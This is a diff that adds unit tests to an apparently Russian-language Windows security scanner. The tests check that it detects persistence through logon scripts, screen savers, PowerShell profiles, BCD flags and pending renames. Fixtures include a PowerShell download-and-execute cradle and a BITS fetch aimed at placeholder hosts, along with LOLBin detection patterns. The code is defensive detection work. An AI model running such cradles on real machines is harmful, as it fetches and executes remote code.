@@ -570,3 +570,104 @@ def test_wmi_subscriptions_skips_benign(monkeypatch):
         {'Class': 'CommandLineEventConsumer', 'Name': 'LogRotate',
          'Command': r'C:\Windows\System32\wevtutil.exe cl Application'}])
     assert deep._wmi_subscriptions() == []
+
+# --- новые проверки тщательного скана (1.3.0) ----------------------------
+
+def _ctx(**kwargs):
+    from rusecurity.core.context import ScanContext
+    return ScanContext(**kwargs)
+
+
+def test_logon_script_detected(monkeypatch):
+    def read_value(hive, key, name, *args, **kwargs):
+        if name == 'UserInitMprLogonScript':
+            return r'C:\Users\u\AppData\Roaming\logon.exe'
+        return None
+
+    monkeypatch.setattr(deep.winapi, 'read_value', read_value)
+    items = deep._logon_scripts(_ctx())
+    assert items
+    assert items[0].category == 'Логон-скрипты'
+    assert items[0].recommended is True
+    assert items[0].fix_line.startswith('HKCU\\Environment')
+
+
+def test_screen_saver_detected(monkeypatch):
+    def read_value(hive, key, name, *args, **kwargs):
+        if name == 'SCRNSAVE.EXE':
+            return r'C:\Users\u\AppData\Local\saver.scr'
+        return None
+
+    monkeypatch.setattr(deep.winapi, 'read_value', read_value)
+    items = deep._screen_saver(_ctx())
+    assert items
+    assert 'SCRNSAVE.EXE' in items[0].title
+    assert items[0].recommended is True
+
+
+def test_pending_renames_detected(monkeypatch):
+    monkeypatch.setattr(deep.winapi, 'read_value', lambda *args, **kwargs: [
+        r'\??\C:\Users\u\AppData\Local\Temp\evil.exe', ''])
+    items = deep._pending_renames()
+    assert items
+    assert items[0].kind == act.MANUAL
+    assert 'evil.exe' in items[0].title
+
+
+def test_autologon_password_not_leaked(monkeypatch):
+    def read_value(hive, key, name, *args, **kwargs):
+        return {'AutoAdminLogon': '1', 'DefaultPassword': 'topsecret'}.get(name)
+
+    monkeypatch.setattr(deep.winapi, 'read_value', read_value)
+    items = deep._autologon()
+    assert len(items) == 2
+    assert items[0].kind == act.REG_SET
+    assert all('topsecret' not in item.title for item in items)
+    assert all('topsecret' not in item.fix_line for item in items)
+
+
+def test_ps_profile_with_suspicious_content(tmp_path, monkeypatch):
+    folder = tmp_path / 'Documents' / 'WindowsPowerShell'
+    folder.mkdir(parents=True)
+    profile = folder / 'Microsoft.PowerShell_profile.ps1'
+    profile.write_text(
+        'iex (New-Object Net.WebClient).DownloadString("http://example.invalid")',
+        encoding='utf-8')
+    items = deep._ps_profiles(_ctx(profiles={'S-1-5-21-1': str(tmp_path)}))
+    assert items
+    assert items[0].fix_line == str(profile)
+    assert items[0].kind == act.FILE
+
+
+def test_bcd_flags_detected(monkeypatch):
+    monkeypatch.setattr(deep.bcd, 'settings',
+                        lambda: {'testsigning': 'Yes',
+                                 'hypervisorlaunchtype': 'Auto'})
+    items = deep._bcd_flags()
+    assert len(items) == 1
+    assert 'testsigning' in items[0].title
+
+
+def test_lolbin_patterns():
+    assert deep._SUSPICIOUS.search('powershell -w hidden -nop -c iex x')
+    assert deep._SUSPICIOUS.search('schtasks /create /tn x /tr y')
+    assert not deep._SUSPICIOUS.search('powershell -NoProfile -File a.ps1')
+
+def test_ps_profile_with_starship_not_flagged(tmp_path, monkeypatch):
+    folder = tmp_path / 'Documents' / 'PowerShell'
+    folder.mkdir(parents=True)
+    profile = folder / 'Microsoft.PowerShell_profile.ps1'
+    profile.write_text('Invoke-Expression (& starship init powershell)',
+                       encoding='utf-8')
+    items = deep._ps_profiles(_ctx(profiles={'S-1-5-21-1': str(tmp_path)}))
+    assert items == []
+
+
+def test_ps_profile_with_bits_transfer_flagged(tmp_path, monkeypatch):
+    folder = tmp_path / 'Documents' / 'PowerShell'
+    folder.mkdir(parents=True)
+    profile = folder / 'Microsoft.PowerShell_profile.ps1'
+    profile.write_text('Start-BitsTransfer -Source http://example.invalid/x',
+                       encoding='utf-8')
+    items = deep._ps_profiles(_ctx(profiles={'S-1-5-21-1': str(tmp_path)}))
+    assert items and items[0].fix_line == str(profile)
